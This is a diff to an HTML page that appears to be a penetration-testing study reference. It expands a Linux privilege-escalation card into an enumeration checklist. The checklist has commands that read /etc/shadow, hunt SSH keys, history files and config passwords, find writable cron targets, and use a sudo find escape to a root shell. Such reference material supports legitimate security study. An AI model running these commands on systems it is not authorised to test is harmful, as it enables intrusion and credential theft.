@@ -1562,7 +1562,7 @@ bash ./linikatz.sh</code></pre><h2 id="linikatz-workflow">Workflow</h2><ol><li>E
             </div>
           </details>
         </article>
-          <article class="cpts-tool is-technique" id="tool-linux-privesc" data-stages="post-compromise" data-ports="" data-search="linux privilege escalation local root on linux technique linux privilege-escalation sudo suid cron capabilities gtfobins post t1548.001 t1068 t1053.003">
+          <article class="cpts-tool is-technique" id="tool-linux-privesc" data-stages="post-compromise" data-ports="" data-search="linux privilege escalation local root on linux technique linux privilege-escalation enumeration sudo suid cron capabilities kernel ssh-keys writable-files path gtfobins post t1548.001 t1068 t1053.003">
           <details>
             <summary class="cpts-card">
               <span class="cpts-card-top">
@@ -1573,14 +1573,28 @@ bash ./linikatz.sh</code></pre><h2 id="linikatz-workflow">Workflow</h2><ol><li>E
               <span class="cpts-card-sum">The checks that turn a user shell into root: sudo rights, SUID binaries, cron jobs, capabilities, writable files and PATH. Run the enumeration, then exploit the one good finding.</span>
             </summary>
             <div class="cpts-tool-open">
-              <div class="cpts-chips"><span class="cpts-chip">privilege-escalation</span><span class="cpts-chip">sudo</span><span class="cpts-chip">suid</span><span class="cpts-chip">cron</span></div>
+              <div class="cpts-chips"><span class="cpts-chip">privilege-escalation</span><span class="cpts-chip">enumeration</span><span class="cpts-chip">sudo</span><span class="cpts-chip">suid</span></div>
               <div class="cpts-tool-body markdown-body">
-                <h2 id="linux-privesc-enumerate">Enumerate</h2><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">id; sudo -l                               # what can I run as root?
-find / -perm -4000 -type f 2&gt;/dev/null    # SUID binaries
-getcap -r / 2&gt;/dev/null                   # file capabilities
-cat /etc/crontab; ls -la /etc/cron.*      # scheduled jobs
-ls -la /etc/passwd /etc/shadow            # writable?
-uname -a; cat /etc/os-release             # kernel / distro for known exploits</code></pre><p>Or run <a href="/cpts/#tool-peass">linPEAS</a> and read the red findings first.</p><h2 id="linux-privesc-common-wins">Common wins</h2><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash"># sudo entry with a GTFOBins escape
+                <h2 id="linux-privesc-enumerate-the-environment">Enumerate the environment</h2><p>Enumeration is the whole game: the exploit is usually just the one misconfiguration the enumeration turned up. Run <a href="/cpts/#tool-peass">linPEAS</a> to sweep everything and read the red/yellow first, but know the manual checks too — a tool that fails to land, or a nuance it misses, is common. Work top to bottom and note everything down.</p><h3 id="linux-privesc-orient-the-first-thirty-seconds">Orient (the first thirty seconds)</h3><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">whoami; id; hostname                 # who am I, my groups, and what does the name hint at
+sudo -l                              # can I run anything as root? often the fastest win -&gt; sudo su
+ip a; route -n; arp -a               # my subnet, other reachable networks, hosts recently contacted
+cat /etc/resolv.conf                 # an internal DNS server = a starting point into Active Directory</code></pre><h3 id="linux-privesc-system-kernel-and-path">System, kernel and PATH</h3><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">cat /etc/os-release                  # distro + version -&gt; available tooling and public exploits
+uname -a                             # kernel version -&gt; known kernel exploits (can crash a box: use with care)
+echo $PATH                           # a writable or relative entry here can be hijacked (see Common wins)
+env                                  # secrets sometimes sit straight in environment variables
+cat /etc/shells                      # valid login shells; note tmux/screen and flag outdated ones</code></pre><h3 id="linux-privesc-users-groups-and-hashes">Users, groups and hashes</h3><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">cat /etc/passwd                      # every account; a hash in field 2 (not &quot;x&quot;) is crackable offline
+grep &#39;sh$&#39; /etc/passwd               # who actually has a login shell
+cat /etc/group; getent group sudo    # group membership — look at sudo, adm, docker, lxd, disk
+cat /etc/shadow                      # if readable: all password hashes -&gt; crack offline</code></pre><p>Identify a hash by its prefix before cracking: <code>$1$</code> MD5crypt, <code>$5$</code> SHA-256, <code>$6$</code> SHA-512, <code>$2a$</code> bcrypt, <code>$7$</code> scrypt, <code>$y$</code> yescrypt, <code>$argon2$</code> Argon2.</p><h3 id="linux-privesc-homes-ssh-keys-history-and-configs">Homes, SSH keys, history and configs</h3><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">ls -la /home/*                       # are other users&#39; home directories readable?
+find / -name &#39;.bash_history&#39; 2&gt;/dev/null -exec ls -l {} \;   # passwords typed as args, git, cron hints
+ls -la ~/.ssh; find / -name &#39;id_*&#39; 2&gt;/dev/null               # private keys -&gt; SSH to this or other hosts
+grep -rniE &#39;password|passwd|cred|secret|api[_-]?key&#39; /etc /var/www /opt /home 2&gt;/dev/null  # creds in configs</code></pre><p>Reuse any password you recover against <strong>every</strong> account (<code>su - user</code>) — password re-use is rife.</p><h3 id="linux-privesc-processes-services-and-jobs">Processes, services and jobs</h3><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">ps aux | grep root                   # services running AS ROOT are the high-value targets
+ps au                                # terminal-attached processes: who else is logged in, doing what
+cat /etc/crontab; ls -la /etc/cron.* /etc/cron.d 2&gt;/dev/null   # scheduled jobs (see the cron angle below)</code></pre><h3 id="linux-privesc-drives-mounts-and-the-wider-filesystem">Drives, mounts and the wider filesystem</h3><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">lsblk; df -h                         # block devices and mounted filesystems
+mount; cat /etc/fstab                # what&#39;s mounted + the config; grep fstab for credentials
+find / -type f -name &#39;.*&#39; 2&gt;/dev/null                  # hidden files anywhere on disk
+ls -la /tmp /var/tmp /dev/shm                          # world-writable scratch space, sometimes loot</code></pre><p>An <strong>unmounted</strong> filesystem in <code>fstab</code> you could mount as root, or sensitive data on an extra drive, is a classic lead.</p><h3 id="linux-privesc-defences-in-place">Defences in place</h3><p>Before making noise, note what is watching: <code>ufw</code>/<code>iptables</code>, AppArmor, SELinux, Fail2ban, Snort, Exec Shield. You often cannot read their config as a low-priv user, but knowing they exist saves wasted effort.</p><h3 id="linux-privesc-writable-files-and-directories-the-bridge-to-exploitation">Writable files and directories (the bridge to exploitation)</h3><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash">find / -path /proc -prune -o -type d -perm -o+w 2&gt;/dev/null   # world-writable DIRS: tool drops, cron targets
+find / -path /proc -prune -o -type f -perm -o+w 2&gt;/dev/null   # world-writable FILES: a script root runs?</code></pre><p>A world-writable script that a root cron job executes, or a writable <code>/etc/passwd</code>, is a direct path to root — see <strong>Common wins</strong>.</p><h2 id="linux-privesc-common-wins">Common wins</h2><pre><span class="bt-code-lang" aria-hidden="true">bash</span><code class="language-bash"># sudo entry with a GTFOBins escape
 sudo -l            # e.g. (root) NOPASSWD: /usr/bin/find
 sudo find . -exec /bin/sh \; -quit
 # SUID GTFOBins binary
